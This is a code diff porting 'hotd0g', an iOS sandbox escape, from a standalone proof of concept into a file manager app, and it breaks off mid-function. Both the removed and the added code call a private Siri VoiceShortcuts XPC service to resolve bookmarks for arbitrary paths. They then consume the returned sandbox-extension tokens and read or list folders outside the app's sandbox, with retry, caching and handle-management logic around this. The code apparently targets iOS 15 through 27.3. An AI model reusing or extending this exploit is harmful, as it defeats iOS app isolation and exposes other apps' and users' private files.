@@ -1,763 +1,436 @@
 //
-//  Hotd0gShim.m
-//  hotd0g
+//  WQHotdog.m
+//  WQ Files
 //
-//  Created by Simon Münch on 7/24/26.
+//  hotd0g by Simon Münch (lostfnm), https://github.com/lostfnm/hotd0g,
+//  GPL-3.0-or-later. See WQHotdog.h for what the bug is.
 //
-
-/*
-     hotd0g - A sandbox escape for iOS 15.0 - 27.3 (RC).
-     Copyright (C) 2026 Simon Münch (lostfnm)
-
-     This program is free software: you can redistribute it and/or modify
-     it under the terms of the GNU General Public License as published by
-     the Free Software Foundation, either version 3 of the License, or
-     (at your option) any later version.
-
-     This program is distributed in the hope that it will be useful,
-     but WITHOUT ANY WARRANTY; without even the implied warranty of
-     MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-     GNU General Public License for more details.
-
-     You should have received a copy of the GNU General Public License
-     along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
+//  Ported from the public proof of concept, trimmed to the capability WQ
+//  Files needs: turn a path into a consumed sandbox-extension handle, and
+//  list a folder after granting it. The bookmark surgery (the hard,
+//  byte-exact part) is kept faithfully.
+//
+//  Enhancements over the first port, adapted from iOSVNNews/M7C10
+//  (WQHotd0gBridge.m, GPL-3.0-or-later) and rooootdev/blobswap:
+//    - the PhotosFileProvider traversal also reaches /private/var/mobile and
+//      /private/var/mobile/Library, so Library paths no longer depend on the
+//      slow LocalStorage inode walk;
+//    - a failed VoiceShortcuts connection is retried and reported with the
+//      missing-entitlement hint (com.apple.developer.siri, XPC 4097);
+//    - carrier discovery accepts the Mobile Documents bookmark itself, a
+//      shared "File Provider Storage" folder, and the saved picker result;
+//    - wq_hotdog_list_dir lets the container parents be listed directly,
+//      which replaces the multi-hour inode scan on iOS 18.
+//
+//  worse_query stays the primary route where it works; hotd0g is used when
+//  worse_query is unavailable (iOS < 26, no App Group, or iOS 27.3 beta 2+),
+//  or first when the user selects Prefer hotd0g.
+//
 
 #import "Hotd0gShim.h"
-#import <FileProvider/FileProvider.h>
+#import "WQAccess.h"           // wq_log
+#import "WQAccessSafety.h"     // WQSiriClientBundleID
+#import <objc/message.h>
+#import <TargetConditionals.h>
 #import <dlfcn.h>
-#import <objc/runtime.h>
-#import <xpc/xpc.h>
 #import <dirent.h>
-#import <sys/stat.h>
-#import <unistd.h>
 #import <errno.h>
 #import <fcntl.h>
-#import <sys/utsname.h>
-#import <sys/sysctl.h>
+#import <string.h>
+#import <sys/stat.h>
+#import <libkern/OSByteOrder.h>
+#import <unistd.h>
+#include <sandbox.h>
 
-extern int64_t sandbox_extension_consume(const char *token);
+extern char *sandbox_extension_issue_file(const char *extension_class, const char *path, uint32_t flags);
+extern int64_t sandbox_extension_consume(const char *extension_token);
 extern int sandbox_extension_release(int64_t handle);
-extern char *sandbox_extension_issue_file(const char *extensionClass, const char *path, uint32_t flags);
 
+// Forward-declared only: we never build a FileProvider object, we read the
+// wrapper the daemon returns by KVC, so the framework need not be linked.
 @class FPSandboxingURLWrapper;
 
-/// resolveBookmarkData: replies with THREE args (wrapper, bookmark, error). Matching the
-/// exact signature matters — a bare (id) reply yields a misleading 4097/INTERRUPTED error.
-@protocol HDVoiceShortcuts <NSObject>
+// The daemon's reply carries three arguments. A bare (id) reply block yields a
+// misleading INTERRUPTED error, so the signature must match exactly.
+@protocol WQHDVoiceShortcuts <NSObject>
 - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
 @end
 
-@protocol HDFileProviderDaemon <NSObject>
-- (void)getDomainsForProviderIdentifier:(NSString *)provider
-                      completionHandler:(void (^)(NSString *providerIdentifier, NSArray *domains, NSError *error))completion;
-- (void)addDomain:(id)domain forProviderIdentifier:(NSString *)provider
-        byImportingDirectoryAtURL:(NSURL *)url nonWrappedURL:(NSURL *)nonWrappedURL
-        userAllowedDBDrop:(BOOL)allowed knownFolders:(NSArray *)knownFolders
-        completionHandler:(void (^)(NSString *domainIdentifier, NSError *error))completion;
-- (void)removeDomain:(id)domain completionHandler:(void (^)(NSError *error))completion;
-- (void)extendSandboxForFileURL:(NSURL *)url fromProviderID:(NSString *)provider
-    toConsumerID:(NSString *)consumer completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, NSError *error))completion;
-- (void)extendBookmarkForFileURL:(NSURL *)url toConsumerID:(NSString *)consumer
-    options:(NSUInteger)options completionHandler:(void (^)(NSData *bookmark, NSError *error))completion;
-- (void)extendBookmarkForItemID:(id)itemID consumerID:(NSString *)consumer
-    completionHandler:(void (^)(NSString *bookmarkableString, NSError *error))completion;
-- (void)documentURLFromItemID:(id)itemID creatingPlaceholderIfMissing:(BOOL)create
-    ignoreAlternateContentsURL:(BOOL)ignore
-    completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, FPSandboxingURLWrapper *alternate, NSError *error))completion;
+// NSXPCConnection's initializer and accessors are marked unavailable on iOS,
+// though the class and its machinery are present. Calling them through this
+// locally-declared protocol (which carries no availability) compiles and runs,
+// the way the original reaches them dynamically.
+@protocol WQHDXPCConnection <NSObject>
+- (instancetype)initWithMachServiceName:(NSString *)name options:(NSUInteger)options;
+@property (readwrite, retain) NSXPCInterface *remoteObjectInterface;
+- (void)setInterruptionHandler:(void (^)(void))handler;
+- (void)setInvalidationHandler:(void (^)(void))handler;
+- (id)remoteObjectProxyWithErrorHandler:(void (^)(NSError *error))handler;
+- (void)resume;
+- (void)invalidate;
 @end
 
-typedef struct __SecTask *SecTaskRef;
-extern SecTaskRef SecTaskCreateFromSelf(CFAllocatorRef allocator);
-extern CFTypeRef SecTaskCopyValueForEntitlement(SecTaskRef task, CFStringRef entitlement, CFErrorRef *error);
+@protocol WQHDXPCInterface <NSObject>
++ (id)interfaceWithProtocol:(Protocol *)protocol;
+- (void)setClasses:(NSSet<Class> *)classes forSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
+- (NSSet<Class> *)classesForSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
+@end
 
-#pragma mark - logging
+#pragma mark - state
 
-static void (^gLog)(NSString *) = nil;
-static id gConn = nil;
-static id<HDVoiceShortcuts> gProxy = nil;
-static BOOL gConnected = NO;
-static NSUInteger gGeneration = 0;
-
-void hd_set_logger(void (^log)(NSString *line)) { gLog = [log copy]; }
-
-static void L(NSString *fmt, ...) {
-    va_list ap; va_start(ap, fmt);
-    NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
-    va_end(ap);
-    fprintf(stdout, "[hotd0g] %s\n", line.UTF8String ?: "(null)");
-    fflush(stdout);
-    NSLog(@"[hotd0g] %@", line);
-    if (gLog) gLog(line);
-}
-
-static NSString *NormalizedPrivatePath(NSString *path) {
-    return [path hasPrefix:@"/var/"] ? [@"/private" stringByAppendingString:path] : (path ?: @"");
-}
-
-#pragma mark - read-only filesystem primitives
-
-static NSString *ModeString(mode_t m) {
-    char s[11];
-    switch (m & S_IFMT) {
-        case S_IFDIR:  s[0] = 'd'; break;
-        case S_IFLNK:  s[0] = 'l'; break;
-        case S_IFREG:  s[0] = '-'; break;
-        case S_IFSOCK: s[0] = 's'; break;
-        case S_IFIFO:  s[0] = 'p'; break;
-        case S_IFCHR:  s[0] = 'c'; break;
-        case S_IFBLK:  s[0] = 'b'; break;
-        default:       s[0] = '?'; break;
-    }
-    const char *rwx = "rwxrwxrwx";
-    for (int i = 0; i < 9; i++) s[i + 1] = (m & (1 << (8 - i))) ? rwx[i] : '-';
-    if (m & S_ISUID) s[3] = (m & S_IXUSR) ? 's' : 'S';
-    if (m & S_ISGID) s[6] = (m & S_IXGRP) ? 's' : 'S';
-    if (m & S_ISVTX) s[9] = (m & S_IXOTH) ? 't' : 'T';
-    s[10] = 0;
-    return @(s);
-}
-
-/// Counts entries without keeping them. -1 means opendir failed; errno is left set.
-static int CountEntries(const char *p) {
-    DIR *d = opendir(p);
-    if (!d) return -1;
-    int n = 0;
-    struct dirent *e;
-    while ((e = readdir(d))) {
-        if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
-        n++;
-    }
-    closedir(d);
-    return n;
-}
-
-/// Used by hd_status; `count` adds the opendir walk.
-static NSDictionary *StatusCommon(NSString *path, BOOL count) {
-    const char *p = path.fileSystemRepresentation;
-    if (!p) return @{ @"exists": @NO, @"errnoValue": @(EINVAL), @"isDir": @NO,
-                      @"readable": @NO, @"writable": @NO, @"listable": @NO,
-                      @"entryCount": @(-1) };
-    struct stat st;
-    BOOL exists = (lstat(p, &st) == 0);
-    int le = exists ? 0 : errno;
-    BOOL isDir = NO;
-    if (exists) {
-        isDir = S_ISDIR(st.st_mode);
-        if (S_ISLNK(st.st_mode)) {
-            struct stat ts;
-            if (stat(p, &ts) == 0) isDir = S_ISDIR(ts.st_mode);
-        }
-    }
-    BOOL readable = (access(p, R_OK) == 0);
-    BOOL writable = (access(p, W_OK) == 0);   // permission query only; writes nothing
-    int n = count && isDir ? CountEntries(p) : -1;
-    return @{ @"exists": @(exists), @"errnoValue": @(le), @"isDir": @(isDir),
-              @"readable": @(readable), @"writable": @(writable),
-              @"listable": @(count ? (n >= 0) : (readable && isDir)),
-              @"entryCount": @(n),
-              @"size": @(exists ? (unsigned long long)st.st_size : 0),
-              @"modeString": exists ? ModeString(st.st_mode) : @"?????????",
-              @"uid": @(exists ? st.st_uid : 0),
-              @"gid": @(exists ? st.st_gid : 0),
-              @"mtime": @(exists ? (double)st.st_mtimespec.tv_sec : 0) };
-}
-
-NSDictionary *hd_status(NSString *path) { return StatusCommon(path, YES); }
-
-NSDictionary *hd_list(NSString *path) {
-    const char *p = path.fileSystemRepresentation;
-    DIR *d = p ? opendir(p) : NULL;
-    if (!d) {
-        int e = p ? errno : EINVAL;
-        return @{ @"ok": @NO, @"errnoValue": @(e), @"entries": @[] };
-    }
-    NSMutableArray *out = [NSMutableArray array];
-    struct dirent *e;
-    int readError = 0;
-    NSUInteger skippedNames = 0;
-    for (;;) {
-        errno = 0;
-        e = readdir(d);
-        if (!e) {
-            readError = errno;
-            break;
-        }
-        if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
-        NSString *name = @(e->d_name);
-        if (!name) {
-            skippedNames++;
-            continue;
-        }
-        NSString *full = [path isEqualToString:@"/"]
-            ? [@"/" stringByAppendingString:name]
-            : [path stringByAppendingPathComponent:name];
-        const char *fp = full.fileSystemRepresentation;
-
-        struct stat st;
-        BOOL haveStat = (fp && lstat(fp, &st) == 0);
-        BOOL isLink = haveStat && S_ISLNK(st.st_mode);
-        BOOL isDir  = haveStat && S_ISDIR(st.st_mode);
-        NSString *linkTarget = nil;
-        BOOL linkIsDir = NO;
-        if (isLink) {
-            char buf[PATH_MAX];
-            ssize_t n = readlink(fp, buf, sizeof(buf) - 1);
-            if (n > 0) { buf[n] = 0; linkTarget = @(buf); }
-            struct stat ts;
-            if (stat(fp, &ts) == 0) linkIsDir = S_ISDIR(ts.st_mode);
-        }
-        [out addObject:@{
-            @"name": name,
-            @"path": full,
-            @"isDir": @(isDir),
-            @"isLink": @(isLink),
-            @"linkTarget": linkTarget ?: @"",
-            @"linkIsDir": @(linkIsDir),
-            @"size": @(haveStat ? (unsigned long long)st.st_size : 0),
-            @"mode": @(haveStat ? st.st_mode : 0),
-            @"modeString": haveStat ? ModeString(st.st_mode) : @"?????????",
-            @"uid": @(haveStat ? st.st_uid : 0),
-            @"gid": @(haveStat ? st.st_gid : 0),
-            @"mtime": @(haveStat ? (double)st.st_mtimespec.tv_sec : 0),
-            @"readable": @(fp && access(fp, R_OK) == 0),
-            @"writable": @(fp && access(fp, W_OK) == 0),
-            @"statted": @(haveStat),
-        }];
-    }
-    closedir(d);
-    if (readError)
-        return @{ @"ok": @NO, @"complete": @NO, @"errnoValue": @(readError),
-                  @"skippedNames": @(skippedNames), @"entries": out };
-    [out sortUsingComparator:^NSComparisonResult(NSDictionary *a, NSDictionary *b) {
-        BOOL da = [a[@"isDir"] boolValue] || [a[@"linkIsDir"] boolValue];
-        BOOL db = [b[@"isDir"] boolValue] || [b[@"linkIsDir"] boolValue];
-        if (da != db) return da ? NSOrderedAscending : NSOrderedDescending;
-        return [a[@"name"] localizedStandardCompare:b[@"name"]];
-    }];
-    return @{ @"ok": @YES, @"complete": @(skippedNames == 0),
-              @"skippedNames": @(skippedNames), @"errnoValue": @0, @"entries": out };
-}
-
-NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long long maxBytes) {
-    const char *p = path.fileSystemRepresentation;
-    int fd = p ? open(p, O_RDONLY) : -1;
-    if (fd < 0) return @{ @"ok": @NO, @"errnoValue": @(p ? errno : EINVAL), @"size": @0 };
-    struct stat st;
-    unsigned long long size = (fstat(fd, &st) == 0) ? (unsigned long long)st.st_size : 0;
-    if (offset && lseek(fd, (off_t)offset, SEEK_SET) < 0) {
-        int e = errno; close(fd);
-        return @{ @"ok": @NO, @"errnoValue": @(e), @"size": @(size) };
-    }
-    NSMutableData *buf = [NSMutableData dataWithLength:(NSUInteger)maxBytes];
-    ssize_t got = read(fd, buf.mutableBytes, (size_t)maxBytes);
-    int e = (got < 0) ? errno : 0;
-    close(fd);
-    if (got < 0) return @{ @"ok": @NO, @"errnoValue": @(e), @"size": @(size) };
-    [buf setLength:(NSUInteger)got];
-    return @{ @"ok": @YES, @"errnoValue": @0, @"size": @(size), @"data": buf };
-}
-
-#pragma mark - the bug
-
-static NSString *TokenPreview(NSData *token) {
-    NSMutableString *s = [NSMutableString string];
-    const unsigned char *b = token.bytes;
-    for (NSUInteger i = 0; i < MIN(token.length, (NSUInteger)320); i++) {
-        if (b[i] >= 0x20 && b[i] < 0x7f) [s appendFormat:@"%c", b[i]];
-        else [s appendFormat:@"\\x%02x", b[i]];
-    }
-    return s;
-}
-
-/// Reads the issued extension class straight out of the token. read-write is
-/// checked FIRST because "read" is a prefix of "read-write".
-static NSString *TokenClass(NSData *token) {
-    NSString *s = [[NSString alloc] initWithData:token encoding:NSASCIIStringEncoding];
-    if (!s) {
-        NSMutableString *m = [NSMutableString string];
-        const unsigned char *b = token.bytes;
-        for (NSUInteger i = 0; i < token.length; i++)
-            [m appendFormat:@"%c", (b[i] >= 0x20 && b[i] < 0x7f) ? b[i] : '.'];
-        s = m;
-    }
-    if ([s containsString:@"com.apple.app-sandbox.read-write"]) return @"read-write";
-    if ([s containsString:@"com.apple.app-sandbox.read"])       return @"read";
-    if ([s containsString:@"com.apple.security.exception"])      return @"exception";
-    return @"unknown";
-}
-
-static void LoadFrameworks(void) {
-    const char *paths[] = {
-        "/System/Library/PrivateFrameworks/VoiceShortcuts.framework/VoiceShortcuts",
-        "/System/Library/PrivateFrameworks/VoiceShortcutClient.framework/VoiceShortcutClient",
-        "/System/Library/PrivateFrameworks/LinkServices.framework/LinkServices",
-        "/System/Library/PrivateFrameworks/LinkMetadata.framework/LinkMetadata",
-        "/System/Library/PrivateFrameworks/WorkflowKit.framework/WorkflowKit",
-        "/System/Library/Frameworks/FileProvider.framework/FileProvider",
-    };
-    for (int i = 0; i < (int)(sizeof(paths) / sizeof(paths[0])); i++) {
-        void *h = dlopen(paths[i], RTLD_NOW);
-        L(@"dlopen %s -> %s", strrchr(paths[i], '/') + 1, h ? "ok" : dlerror());
-    }
-}
-
-static NSLock *ConnectLock(void) {
-    static NSRecursiveLock *l;
+static NSRecursiveLock *wq_hd_lock(void)
+{
+    static NSRecursiveLock *lock;
     static dispatch_once_t once;
-    dispatch_once(&once, ^{ l = [NSRecursiveLock new]; });
-    return l;
+    dispatch_once(&once, ^{ lock = [NSRecursiveLock new]; });
+    return lock;
 }
 
-NSDictionary *hd_connect(void) {
-    setvbuf(stdout, NULL, _IONBF, 0);
-    NSLock *lock = ConnectLock();
+static NSString *gHDStatus = @"not probed yet";
+static CFAbsoluteTime gHDLastConnectFailure;
+static CFAbsoluteTime gHDLastCarrierAttempt;
+static BOOL gHDConnected;
+// Bumped by wq_hotdog_reset. A connection attempt publishes what it found
+// only if this is unchanged since it began (review Dec 19), so a probe that
+// was running when the route changed can't install a connection or a
+// failure afterwards. Guarded by wq_hd_lock.
+static uint64_t gHDConnectGeneration;
+// Why the last attempt failed, for callers that waited for it.
+static NSString *gHDLastConnectDetail;
+// The service answered the connection test (resolving a bookmark to WQ Files'
+// own temp folder) with EPERM. Seen on iOS 15.8.8 after many grants across
+// launches: it then refuses everything until it is restarted (a device
+// restart does that); a fresh WQ Files launch doesn't help.
+static BOOL gHDServiceRefused;
+// Why siriactionsd refuses WQ Files, when the signature is the reason (see
+// wq_hd_identity_check); nil when it isn't, or not checked yet.
+static NSString *gHDIdentityProblem;
+static BOOL gHDCarrierSearched;
+// The last full carrier search ran to the end and found none; cleared when
+// a carrier is installed and on reset.
+static BOOL gHDCarrierSearchFailed;
+static NSData *gCarrierBM;
+static NSString *gCarrierBlob;
+static NSMutableDictionary<NSString *, NSNumber *> *gHDFailedPaths;
+
+// A short negative cache: a folder that just failed is retried after a few
+// seconds (a picker result, a cold daemon). It must not retry 200 containers
+// per scan while the signature or carrier is broken.
+static const NSTimeInterval kWQHDFailureRetry __attribute__((unused)) = 6.0;
+static const NSTimeInterval kWQHDConnectRetry __attribute__((unused)) = 5.0;
+// The automatic carrier search (bookmarks of several folders and one XPC
+// call) finds nothing on a device without iCloud Drive, however often it is
+// asked. The folder retry above made it run every few seconds of activity.
+static const NSTimeInterval kWQHDCarrierSearchRetry __attribute__((unused)) = 300.0;
+
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static void wq_hd_set_status(NSString *status)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
     [lock lock];
-    // Only a connection whose control call succeeded is reusable. The previous
-    // version kept gProxy after an interruption, so every later call reported
-    // ok=true without a live peer.
-    if (gConnected && gProxy && gConn) {
-        [lock unlock];
-        L(@"hd_connect: reusing the live connection");
-        return @{ @"ok": @YES, @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil),
-                  @"control": @"reused", @"shortcutCount": @(-1) };
-    }
-
-    gConnected = NO;
-    if (gConn) {
-        [gConn invalidate];
-        gConn = nil;
-    }
-    gProxy = nil;
-    gGeneration++;
-    NSUInteger generation = gGeneration;
-
-    LoadFrameworks();
-
-    Class connCls = NSClassFromString(@"NSXPCConnection");
-    if (!connCls) { [lock unlock]; return @{ @"ok": @NO, @"error": @"NSXPCConnection absent" }; }
-    gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
-                                  withObject:@"com.apple.siri.VoiceShortcuts.xpc"
-                                  withObject:nil];
-    if (!gConn) { [lock unlock]; return @{ @"ok": @NO, @"error": @"could not create NSXPCConnection" }; }
-
-    // Build the interface from the daemon's REAL protocol so the wire signature
-    // cannot be mine to get wrong; fall back to the local declaration only if the
-    // framework did not load.
-    Protocol *real = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
-    NSXPCInterface *iface = real
-        ? [NSXPCInterface interfaceWithProtocol:real]
-        : [NSXPCInterface interfaceWithProtocol:@protocol(HDVoiceShortcuts)];
-    L(real ? @"interface built from REAL VCVoiceShortcutManagerXPCInterface"
-           : @"WARNING: real protocol absent, using local declaration");
-    [gConn setRemoteObjectInterface:iface];
-    [gConn setInterruptionHandler:^{
-        [lock lock];
-        if (gGeneration == generation) {
-            gConnected = NO;
-            gProxy = nil;
-            gConn = nil;
-        }
-        [lock unlock];
-        L(@"!! INTERRUPTED (connection state cleared)");
-    }];
-    [gConn setInvalidationHandler:^{
-        [lock lock];
-        if (gGeneration == generation) {
-            gConnected = NO;
-            gProxy = nil;
-            gConn = nil;
-        }
-        [lock unlock];
-        L(@"!! INVALIDATED (connection state cleared)");
-    }];
-    [gConn resume];
-    L(@"xpc_connect com.apple.siri.VoiceShortcuts.xpc -> resumed");
-
-    __block NSString *proxyError = nil;
-    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
-        proxyError = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code,
-                      e.localizedDescription ?: @""];
-        L(@"proxy error: %@", proxyError);
-    }];
-
-    // Harness control first. If this does not reply, nothing below it means anything.
-    __block NSNumber *count = nil;
-    __block NSString *cerr = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
-        if (shortcuts) count = @(shortcuts.count);
-        if (error) cerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(sem);
-    }];
-    BOOL timedOut = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
-    if (timedOut || cerr || proxyError) {
-        NSString *why = timedOut ? @"no reply within 8s" : (cerr ?: proxyError);
-        L(@"CONTROL getVoiceShortcuts -> failed: %@", why);
-        if (gGeneration == generation) {
-            gConnected = NO;
-            [gConn invalidate];
-            gConn = nil;
-            gProxy = nil;
-        }
-        [lock unlock];
-        return @{ @"ok": @NO, @"protocolReal": @(real != nil),
-                  @"control": why, @"shortcutCount": @(-1),
-                  @"error": why };
-    }
-    gConnected = YES;
-    L(@"CONTROL getVoiceShortcuts -> count=%@ error=%@", count ?: @"nil", cerr ?: @"none");
+    gHDStatus = [status copy] ?: @"unknown";
     [lock unlock];
-    return @{ @"ok": @YES, @"protocolReal": @(real != nil),
-              @"control": count ? [NSString stringWithFormat:@"%@ shortcuts", count] : @"replied",
-              @"shortcutCount": count ?: @(-1) };
 }
+#endif
 
-void hd_disconnect(void) {
-    NSLock *lock = ConnectLock();
+NSString *wq_hotdog_status(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
     [lock lock];
-    gGeneration++;
-    gConnected = NO;
-    gProxy = nil;
-    id conn = gConn;
-    gConn = nil;
+    NSString *status = [gHDStatus copy] ?: @"unknown";
     [lock unlock];
-    if (conn) [conn invalidate];
-    L(@"hd_disconnect: connection released");
+    return status;
 }
 
-NSDictionary *hd_grant(NSString *path) {
-    if (!gProxy) {
-        NSDictionary *c = hd_connect();
-        if (![c[@"ok"] boolValue])
-            return @{ @"ok": @NO, @"stage": @"connect", @"tokenClass": @"none",
-                      @"tokenBytes": @0, @"handle": @(-1),
-                      @"error": c[@"error"] ?: @"connect failed" };
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static BOOL wq_hd_path_recently_failed(NSString *path)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    NSNumber *at = gHDFailedPaths[path];
+    BOOL recent = at && CFAbsoluteTimeGetCurrent() - at.doubleValue < kWQHDFailureRetry;
+    [lock unlock];
+    return recent;
+}
+
+static void wq_hd_note_failure(NSString *path)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    if (!gHDFailedPaths) gHDFailedPaths = [NSMutableDictionary new];
+    if (gHDFailedPaths.count > 2048) [gHDFailedPaths removeAllObjects];
+    gHDFailedPaths[path] = @(CFAbsoluteTimeGetCurrent());
+    [lock unlock];
+}
+
+#endif
+
+static void wq_hd_clear_failures(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    [gHDFailedPaths removeAllObjects];
+    gHDLastConnectFailure = 0;
+    gHDLastCarrierAttempt = 0;
+    [lock unlock];
+}
+
+#pragma mark - one connection attempt at a time
+
+// Concurrent health checks, listings and grants each used to probe the
+// service on their own: two successes left two live connections, and a late
+// failure marked hotd0g disconnected after another caller had connected
+// (review Dec 19). Now one attempt runs and the others wait for its result.
+// The gate is held only to start and finish an attempt, never during the
+// XPC wait itself, and never while wq_hd_lock is held.
+static BOOL gHDConnecting;   // guarded by the gate
+
+static NSCondition *wq_hd_connect_gate(void)
+{
+    static NSCondition *gate;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ gate = [NSCondition new]; });
+    return gate;
+}
+
+static __attribute__((unused)) uint64_t wq_hd_generation(void)
+{
+    NSRecursiveLock *lock = wq_hd_lock();
+    [lock lock];
+    uint64_t generation = gHDConnectGeneration;
+    [lock unlock];
+    return generation;
+}
+
+// `settled` says what is already known: 1 connected, 0 failed recently (no
+// new attempt yet), -1 neither. It is asked again after waiting for the
+// attempt in flight, so a waiter takes that attempt's result.
+static __attribute__((unused)) BOOL wq_hd_connect_single(int (^settled)(void), BOOL (^attempt)(void))
+{
+    NSCondition *gate = wq_hd_connect_gate();
+    [gate lock];
+    while (gHDConnecting) [gate wait];
+    int known = settled();
+    if (known >= 0) {
+        [gate unlock];
+        return known == 1;
     }
-
-    NSDictionary *before = hd_status(path);
-    L(@"grant %@", path);
-    L(@"  BEFORE exists=%@ readable=%@ writable=%@ listable=%@ entries=%@ errno=%@",
-      before[@"exists"], before[@"readable"], before[@"writable"],
-      before[@"listable"], before[@"entryCount"], before[@"errnoValue"]);
-
-    // bookmarkDataWithOptions: fails (NSCocoaError 260) for a path that cannot be
-    // lstat'd, so such a path cannot be probed this way at all. errno=2 in the
-    // pre-state means UNTESTED, not denied.
-    if (![before[@"exists"] boolValue]) {
-        L(@"  cannot lstat (errno=%@) -> UNTESTED, bookmark cannot be built", before[@"errnoValue"]);
-        return @{ @"ok": @NO, @"stage": @"lstat", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": [NSString stringWithFormat:@"lstat failed, errno=%@ — UNTESTED, not denied",
-                             before[@"errnoValue"]] };
+    gHDConnecting = YES;
+    [gate unlock];
+    BOOL ok = NO;
+    @try {
+        ok = attempt();
+    } @finally {
+        [gate lock];
+        gHDConnecting = NO;
+        [gate broadcast];
+        [gate unlock];
     }
+    return ok;
+}
 
-    NSError *bmErr = nil;
-    NSURL *target = [NSURL fileURLWithPath:path];
-    NSData *bm = [target bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil
-                                   relativeToURL:nil error:&bmErr];
-    if (!bm.length) {
-        L(@"  bookmarkDataWithOptions failed: %@ %ld", bmErr.domain, (long)bmErr.code);
-        return @{ @"ok": @NO, @"stage": @"bookmark", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": [NSString stringWithFormat:@"%@ %ld — UNTESTED, not denied",
-                             bmErr.domain, (long)bmErr.code] };
-    }
-    L(@"  bookmark built: %lu B", (unsigned long)bm.length);
+// Takes the current connection out (called with wq_hd_lock held) and closes
+// it (called without). Device code only; no-ops on the Mac.
+static id wq_hd_take_connection(void);
+static void wq_hd_close_connection(id connection);
 
-    __block NSData *scope = nil;
-    __block NSString *resolved = nil;
-    __block NSString *xerr = nil;
-    __block NSString *wrapperClass = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *bookmark, NSError *error) {
-        id wo = (id)w;
-        if (wo) {
-            wrapperClass = NSStringFromClass([wo class]);
-            @try {
-                scope = [wo valueForKey:@"scope"];
-                resolved = [[wo valueForKey:@"url"] path];
-            } @catch (NSException *ex) {
-                xerr = [NSString stringWithFormat:@"KVC on wrapper: %@", ex.reason];
-            }
-        }
-        if (error) xerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(sem);
-    }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0) {
-        L(@"  resolveBookmarkData -> NO REPLY within 8s");
-        return @{ @"ok": @NO, @"stage": @"timeout", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": @"no reply within 8s" };
-    }
-    L(@"  resolveBookmarkData -> wrapper=%@ url=%@ scope=%luB error=%@",
-      wrapperClass ?: @"nil", resolved ?: @"nil", (unsigned long)scope.length, xerr ?: @"none");
+#pragma mark - sandbox extension primitives (resolved like worse_query does)
 
-    if (!scope.length) {
-        // Only NSPOSIXErrorDomain 1 back from the daemon is a real denial.
-        return @{ @"ok": @NO, @"stage": @"no-token", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before,
-                  @"after": hd_status(path),
-                  @"resolvedPath": resolved ?: @"",
-                  @"error": xerr ?: @"no scope token in reply" };
-    }
+#if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
+static int64_t wq_hd_consume(const char *token)
+{
+    typedef int64_t (*consume_fn)(const char *);
+    static consume_fn consume;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ consume = (consume_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume"); });
+    return consume ? consume(token) : -1;
+}
 
-    NSString *cls = TokenClass(scope);
+static void wq_hd_release(int64_t handle)
+{
+    typedef int (*release_fn)(int64_t);
+    static release_fn release;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ release = (release_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_release"); });
+    if (release && handle >= 0) release(handle);
+}
+
+// The extra extensions a reply carries were consumed and never released.
+// The kernel limits how many extensions a process holds, and WQAccess keeps
+// its own grants under that (192); these weren't counted, so with them on
+// every reply (iOS 15.8.8) grants started failing after a few hundred
+// folders. Keep the most recent ones and release the oldest.
+static void wq_hd_hold_extra(int64_t handle, NSString *kind)
+{
+    if (handle < 0) return;
+    static NSMutableArray<NSNumber *> *held;
+    static NSUInteger seen;
+    static NSLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ held = [NSMutableArray new]; lock = [NSLock new]; });
+    [lock lock];
